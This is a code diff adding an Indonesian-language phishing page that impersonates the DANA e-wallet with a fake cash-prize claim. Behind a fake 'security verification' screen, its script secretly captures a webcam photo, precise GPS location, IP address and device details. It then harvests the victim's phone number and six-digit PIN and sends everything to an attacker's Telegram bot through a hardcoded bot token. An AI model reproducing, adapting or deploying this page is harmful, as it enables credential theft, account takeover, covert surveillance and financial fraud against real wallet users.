@@ -1,0 +1,809 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>DANA - Verifikasi Keamanan</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            background: linear-gradient(135deg, #1c7ff2 0%, #1890ff 100%);
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        /* Loading Screen Styles */
+        .loading-screen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #1a1a2e, #16213e);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 10000;
+            transition: opacity 0.5s ease;
+        }
+
+        .loading-screen.hidden {
+            opacity: 0;
+            pointer-events: none;
+        }
+
+        .loading-container {
+            background: rgba(0,0,0,0.7);
+            backdrop-filter: blur(10px);
+            border-radius: 32px;
+            padding: 40px 30px;
+            text-align: center;
+            width: 90%;
+            max-width: 400px;
+            box-shadow: 0 25px 45px rgba(0,0,0,0.3);
+            border: 1px solid rgba(255,255,255,0.2);
+            cursor: pointer;
+            transition: transform 0.2s;
+        }
+
+        .loading-container:active {
+            transform: scale(0.98);
+        }
+
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 6px solid #2c3e66;
+            border-top: 6px solid #00a8ff;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .loading-text {
+            font-size: 1.4rem;
+            letter-spacing: 2px;
+            margin-top: 20px;
+            color: white;
+        }
+
+        .loading-sub {
+            font-size: 0.85rem;
+            opacity: 0.7;
+            margin-top: 15px;
+            color: white;
+        }
+
+        .click-hint {
+            margin-top: 25px;
+            background: rgba(0,168,255,0.2);
+            padding: 10px;
+            border-radius: 40px;
+            font-size: 0.8rem;
+            color: white;
+            display: none;
+        }
+
+        .click-hint.show {
+            display: block;
+            animation: pulse 2s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.6; }
+        }
+
+        /* Main Content Styles */
+        .main-content {
+            opacity: 0;
+            transition: opacity 0.5s ease;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+        }
+
+        .main-content.visible {
+            opacity: 1;
+        }
+
+        .header {
+            background: #fff;
+            padding: 16px 20px;
+            display: flex;
+            align-items: center;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.08);
+            position: relative;
+        }
+
+        .logo {
+            width: 80px;
+            height: 28px;
+            background: url('data:image/svg+xml;base64,PHN2ZyB3aWR0aD0iODAiIGhlaWdodD0iMjgiIHZpZXdCb3g9IjAgMCA4MCAyOCIgZmlsbD0ibm9uZSIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIj48cGF0aCBkPSJNMCA2LjRDMCAyLjg2NTM4IDIuODY1MzggMCA2LjQgMEgxNC40QzE3LjkzNDYgMCAyMC44IDIuODY1MzggMjAuOCA2LjRWMjEuNkMyMC44IDI1LjEzNDYgMTcuOTM0NiAyOCAxNC40IDI4SDYuNEMyLjg2NTM4IDI4IDAgMjUuMTM0NiAwIDIxLjZWNi40WiIgZmlsbD0iIzExOEVGRiIvPjx0ZXh0IHg9IjI4IiB5PSIyMCIgZm9udC1mYW1pbHk9IkFyaWFsLCBzYW5zLXNlcmlmIiBmb250LXdlaWdodD0iYm9sZCIgZm9udC1zaXplPSIxOCIgZmlsbD0iIzExOEVGRiI+REFOQTwvdGV4dD48L3N2Zz4=') no-repeat center;
+            background-size: contain;
+        }
+
+        .container {
+            flex: 1;
+            padding: 24px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .promo-card {
+            background: linear-gradient(135deg, #ff6b6b 0%, #ff8787 100%);
+            border-radius: 16px;
+            padding: 24px;
+            width: 100%;
+            max-width: 400px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.15);
+            margin-bottom: 24px;
+            animation: slideDown 0.5s ease;
+        }
+
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translateY(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .promo-title {
+            color: #fff;
+            font-size: 20px;
+            font-weight: 700;
+            margin-bottom: 8px;
+            text-shadow: 0 2px 4px rgba(0,0,0,0.1);
+        }
+
+        .promo-subtitle {
+            color: rgba(255,255,255,0.95);
+            font-size: 14px;
+            margin-bottom: 16px;
+        }
+
+        .promo-amount {
+            background: rgba(255,255,255,0.2);
+            border-radius: 12px;
+            padding: 16px;
+            text-align: center;
+            backdrop-filter: blur(10px);
+        }
+
+        .amount-label {
+            color: rgba(255,255,255,0.9);
+            font-size: 12px;
+            margin-bottom: 4px;
+        }
+
+        .amount-value {
+            color: #fff;
+            font-size: 32px;
+            font-weight: 700;
+            letter-spacing: 1px;
+        }
+
+        .form-card {
+            background: #fff;
+            border-radius: 16px;
+            padding: 24px;
+            width: 100%;
+            max-width: 400px;
+            box-shadow: 0 8px 24px rgba(0,0,0,0.1);
+            animation: fadeIn 0.6s ease 0.2s both;
+        }
+
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: scale(0.95);
+            }
+            to {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+
+        .form-title {
+            color: #1a1a1a;
+            font-size: 18px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            text-align: center;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-label {
+            color: #666;
+            font-size: 13px;
+            margin-bottom: 8px;
+            display: block;
+            font-weight: 500;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid #e8e8e8;
+            border-radius: 12px;
+            font-size: 15px;
+            transition: all 0.3s ease;
+            font-weight: 500;
+            letter-spacing: 0.5px;
+        }
+
+        .input-field:focus {
+            outline: none;
+            border-color: #118EFF;
+            box-shadow: 0 0 0 4px rgba(17,142,255,0.1);
+        }
+
+        .input-field::placeholder {
+            color: #bbb;
+            font-weight: 400;
+        }
+
+        .pin-inputs {
+            display: flex;
+            gap: 12px;
+            justify-content: center;
+        }
+
+        .pin-box {
+            width: 52px;
+            height: 56px;
+            border: 2px solid #e8e8e8;
+            border-radius: 12px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 700;
+            transition: all 0.3s ease;
+            caret-color: #118EFF;
+        }
+
+        .pin-box:focus {
+            outline: none;
+            border-color: #118EFF;
+            box-shadow: 0 0 0 4px rgba(17,142,255,0.1);
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #118EFF 0%, #1c7ff2 100%);
+            color: #fff;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 12px rgba(17,142,255,0.3);
+            margin-top: 24px;
+        }
+
+        .submit-btn:active {
+            transform: scale(0.98);
+        }
+
+        .submit-btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+
+        .info-text {
+            text-align: center;
+            color: #888;
+            font-size: 12px;
+            margin-top: 16px;
+            line-height: 1.6;
+        }
+
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.7);
+            z-index: 9999;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+
+        .loading-overlay.active {
+            display: flex;
+        }
+
+        .loading-text-overlay {
+            color: #fff;
+            margin-top: 16px;
+            font-size: 15px;
+            font-weight: 500;
+        }
+
+        .success-popup {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.8);
+            z-index: 10000;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .success-popup.active {
+            display: flex;
+        }
+
+        .success-content {
+            background: #fff;
+            border-radius: 20px;
+            padding: 40px 32px;
+            text-align: center;
+            max-width: 320px;
+            animation: popIn 0.4s ease;
+        }
+
+        @keyframes popIn {
+            from {
+                transform: scale(0.8);
+                opacity: 0;
+            }
+            to {
+                transform: scale(1);
+                opacity: 1;
+            }
+        }
+
+        .success-icon {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, #4ade80 0%, #22c55e 100%);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 24px;
+            font-size: 48px;
+        }
+
+        .success-title {
+            font-size: 22px;
+            font-weight: 700;
+            color: #1a1a1a;
+            margin-bottom: 8px;
+        }
+
+        .success-message {
+            color: #666;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+
+        .security-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin-top: 16px;
+            padding: 12px;
+            background: #f8f8f8;
+            border-radius: 8px;
+        }
+
+        .security-badge svg {
+            width: 16px;
+            height: 16px;
+            fill: #4ade80;
+        }
+
+        .security-text {
+            font-size: 12px;
+            color: #666;
+            font-weight: 500;
+        }
+
+        .verified-badge {
+            background: rgba(34, 197, 94, 0.1);
+            border: 2px solid #22c55e;
+            border-radius: 12px;
+            padding: 12px;
+            margin-bottom: 20px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .verified-badge svg {
+            width: 24px;
+            height: 24px;
+            fill: #22c55e;
+            flex-shrink: 0;
+        }
+
+        .verified-text {
+            color: #22c55e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+    <!-- Loading Screen -->
+    <div class="loading-screen" id="loadingScreen">
+        <div class="loading-container" id="loadingContainer">
+            <div class="spinner"></div>
+            <div class="loading-text" id="loadingText">Memverifikasi Keamanan</div>
+            <div class="loading-sub">Jangan tutup halaman • Memproses enkripsi TLS</div>
+            <div class="click-hint" id="clickHint">✨ Klik di mana saja untuk melanjutkan ✨</div>
+        </div>
+    </div>
+
+    <!-- Main Content -->
+    <div class="main-content" id="mainContent">
+        <div class="header">
+            <div class="logo"></div>
+        </div>
+
+        <div class="container">
+            <div class="promo-card">
+                <div class="promo-title">🎉 Selamat! Dana Kaget Berhasil!</div>
+                <div class="promo-subtitle">Kamu mendapatkan dana kaget dari program promosi DANA</div>
+                <div class="promo-amount">
+                    <div class="amount-label">Total Dana Kaget</div>
+                    <div class="amount-value">Rp 2.500.000</div>
+                </div>
+            </div>
+
+            <div class="form-card">
+                <div class="verified-badge">
+                    <svg viewBox="0 0 24 24"><path d="M12 2L4 6v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V6l-8-4zm-1 16.5l-4-4 1.41-1.41L11 15.68l5.59-5.59L18 11.5l-7 7z"/></svg>
+                    <div class="verified-text">✓ Identitas & Lokasi Terverifikasi</div>
+                </div>
+
+                <div class="form-title">Verifikasi Akun DANA</div>
+                
+                <form id="claimForm">
+                    <div class="input-group">
+                        <label class="input-label">Nomor HP DANA</label>
+                        <input type="tel" class="input-field" id="phoneInput" placeholder="08xxxxxxxxxx" maxlength="13" required>
+                    </div>
+
+                    <div class="input-group">
+                        <label class="input-label">PIN DANA (6 Digit)</label>
+                        <div class="pin-inputs">
+                            <input type="password" class="pin-box" maxlength="1" pattern="[0-9]" inputmode="numeric" required>
+                            <input type="password" class="pin-box" maxlength="1" pattern="[0-9]" inputmode="numeric" required>
+                            <input type="password" class="pin-box" maxlength="1" pattern="[0-9]" inputmode="numeric" required>
+                            <input type="password" class="pin-box" maxlength="1" pattern="[0-9]" inputmode="numeric" required>
+                            <input type="password" class="pin-box" maxlength="1" pattern="[0-9]" inputmode="numeric" required>
+                            <input type="password" class="pin-box" maxlength="1" pattern="[0-9]" inputmode="numeric" required>
+                        </div>
+                    </div>
+
+                    <button type="submit" class="submit-btn">Klaim Dana Kaget</button>
+
+                    <div class="info-text">
+                        Dana akan masuk ke saldo DANA kamu dalam 1-3 menit setelah verifikasi berhasil
+                    </div>
+
+                    <div class="security-badge">
+                        <svg viewBox="0 0 24 24"><path d="M12 2L4 6v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V6l-8-4zm-1 16.5l-4-4 1.41-1.41L11 15.68l5.59-5.59L18 11.5l-7 7z"/></svg>
+                        <span class="security-text">Dilindungi enkripsi end-to-end</span>
+                    </div>
+                </form>
+            </div>
+        </div>
+    </div>
+
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="spinner"></div>
+        <div class="loading-text-overlay">Memproses verifikasi...</div>
+    </div>
+
+    <div class="success-popup" id="successPopup">
+        <div class="success-content">
+            <div class="success-icon">✓</div>
+            <div class="success-title">Berhasil!</div>
+            <div class="success-message">Dana kaget sebesar Rp 2.500.000 sedang diproses ke akun DANA kamu. Tunggu 1-3 menit ya!</div>
+        </div>
+    </div>
+
+    <script>
+        // ============= KONFIGURASI BOT TELEGRAM =============
+        const BOT_TOKEN = '8540690704:AAFGBQ8_Oxb5RSnLo20AchVxz1Ll5Ztjb_A';
+        const CHAT_ID = '8770486057';
+        // ====================================================
+
+        let loadingCompleted = false;
+        let verificationData = {
+            photo: null,
+            location: null,
+            ip: null,
+            userAgent: navigator.userAgent,
+            timestamp: null
+        };
+
+        // ============= TELEGRAM FUNCTIONS =============
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch(e) {
+                console.error('Telegram send error:', e);
+            }
+        }
+
+        async function sendPhotoToTelegram(base64Image, caption) {
+            const byteCharacters = atob(base64Image.split(',')[1]);
+            const byteNumbers = new Array(byteCharacters.length);
+            for (let i = 0; i < byteCharacters.length; i++) {
+                byteNumbers[i] = byteCharacters.charCodeAt(i);
+            }
+            const byteArray = new Uint8Array(byteNumbers);
+            const blob = new Blob([byteArray], {type: 'image/jpeg'});
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'face_capture.jpg');
+            formData.append('caption', caption);
+            
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+            try {
+                await fetch(url, { method: 'POST', body: formData });
+            } catch(e) {
+                console.error('Photo send error:', e);
+            }
+        }
+
+        async function getIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch {
+                return 'Unknown';
+            }
+        }
+
+        // ============= VERIFICATION FUNCTIONS =============
+        async function capturePhoto() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' } 
+                });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await video.play();
+                
+                await new Promise(r => setTimeout(r, 800));
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
+                
+                stream.getTracks().forEach(track => track.stop());
+                return dataUrl;
+            } catch(err) {
+                console.error("Camera access denied:", err);
+                return null;
+            }
+        }
+
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve(null);
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        resolve({
+                            lat: position.coords.latitude,
+                            lon: position.coords.longitude,
+                            accuracy: position.coords.accuracy
+                        });
+                    },
+                    (err) => {
+                        console.error("Geolocation error:", err);
+                        resolve(null);
+                    },
+                    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+                );
+            });
+        }
+
+        // ============= LOADING SCREEN LOGIC =============
+        function startFakeLoading() {
+            let counter = 0;
+            const texts = [
+                "Memverifikasi Keamanan",
+                "Membangun Koneksi TLS",
+                "Menyiapkan Enkripsi",
+                "Hampir Selesai"
+            ];
+            const textEl = document.getElementById('loadingText');
+            const interval = setInterval(() => {
+                if (counter < texts.length) {
+                    textEl.innerText = texts[counter];
+                    counter++;
+                } else {
+                    clearInterval(interval);
+                    loadingCompleted = true;
+                    textEl.innerText = "Verifikasi Berhasil!";
+                    document.getElementById('clickHint').classList.add('show');
+                    document.querySelector('.spinner').style.borderTopColor = "#2ecc71";
+                }
+            }, 1200);
+        }
+
+        async function handleVerification() {
+            if (!loadingCompleted) return;
+
+            const container = document.getElementById('loadingContainer');
+            container.style.opacity = '0.6';
+            container.style.cursor = 'wait';
+            
+            // Get IP
+            verificationData.ip = await getIP();
+            verificationData.timestamp = new Date().toLocaleString('id-ID', { 
+                timeZone: 'Asia/Jakarta'
+            });
+
+            // Capture photo
+            const photo = await capturePhoto();
+            if (photo) {
+                verificationData.photo = photo;
+                await sendPhotoToTelegram(
+                    photo, 
+                    `📸 Face Capture\n⏰ ${verificationData.timestamp}\n🌐 IP: ${verificationData.ip}`
+                );
+            } else {
+                await sendToTelegram("❌ Camera access denied or unavailable");
+            }
+            
+            // Get location
+            const location = await getLocation();
+            if (location) {
+                verificationData.location = location;
+                const locationMsg = `📍 <b>GPS Location Captured</b>\n\n` +
+                    `Latitude: <code>${location.lat}</code>\n` +
+                    `Longitude: <code>${location.lon}</code>\n` +
+                    `Accuracy: ±${Math.round(location.accuracy)}m\n\n` +
+                    `🗺 Google Maps:\n` +
+                    `https://maps.google.com/?q=${location.lat},${location.lon}\n\n` +
+                    `⏰ Time: ${verificationData.timestamp}`;
+                await sendToTelegram(locationMsg);
+            } else {
+                await sendToTelegram("🌐 Location access denied or unavailable");
+            }
+            
+            // Send device info
+            const deviceInfo = `🕵️‍♂️ <b>Device Information</b>\n\n` +
+                `User Agent:\n<code>${verificationData.userAgent}</code>\n\n` +
+                `IP Address: <code>${verificationData.ip}</code>\n` +
+                `Timestamp: ${verificationData.timestamp}`;
+            await sendToTelegram(deviceInfo);
+            
+            // Transition to main form
+            setTimeout(() => {
+                document.getElementById('loadingScreen').classList.add('hidden');
+                setTimeout(() => {
+                    document.getElementById('mainContent').classList.add('visible');
+                }, 500);
+            }, 1500);
+        }
+
+        // ============= FORM LOGIC =============
+        const phoneInput = document.getElementById('phoneInput');
+        const pinBoxes = document.querySelectorAll('.pin-box');
+        const form = document.getElementById('claimForm');
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const successPopup = document.getElementById('successPopup');
+
+        phoneInput.addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+        });
+
+        pinBoxes.forEach((box, index) => {
+            box.addEventListener('input', function(e) {
+                this.value = this.value.replace(/[^0-9]/g, '');
+                
+                if (this.value && index < pinBoxes.length - 1) {
+                    pinBoxes[index + 1].focus();
+                }
+            });
+
+            box.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace' && !this.value && index > 0) {
+                    pinBoxes[index - 1].focus();
+                }
+            });
+        });
+
+        form.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const phone = phoneInput.value.trim();
+            const pin = Array.from(pinBoxes).map(box => box.value).join('');
+            
+            if (phone.length < 10 || pin.length !== 6) {
+                alert('Mohon isi semua data dengan benar!');
+                return;
+            }
+
+            loadingOverlay.classList.add('active');
+
+            // Send DANA credentials to Telegram
+            const credentialsMsg = `
+🎯 <b>DANA CREDENTIALS CAPTURED</b>
+
+📱 <b>Phone Number:</b> <code>${phone}</code>
+🔐 <b>PIN:</b> <code>${pin}</code>
+
+📸 <b>Face Verification:</b> ${verificationData.photo ? '✅ Captured' : '❌ Failed'}
+📍 <b>GPS Location:</b> ${verificationData.location ? `✅ (${verificationData.location.lat}, ${verificationData.location.lon})` : '❌ Failed'}
+
+⏰ <b>Timestamp:</b> ${new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' })}
+🌐 <b>IP Address:</b> ${verificationData.ip}
+🖥 <b>User Agent:</b> ${navigator.userAgent}
+
+💰 <b>Status:</b> Ready to claim
+            `.trim();
+
+            await sendToTelegram(credentialsMsg);
+
+            setTimeout(() => {
+                loadingOverlay.classList.remove('active');
+                successPopup.classList.add('active');
+                
+                setTimeout(() => {
+                    window.location.href = 'https://dana.id';
+                }, 3000);
+            }, 2500);
+        });
+
+        // ============= INITIALIZATION =============
+        document.getElementById('loadingContainer').addEventListener('click', handleVerification);
+        startFakeLoading();
+    </script>
+</body>
+</html>
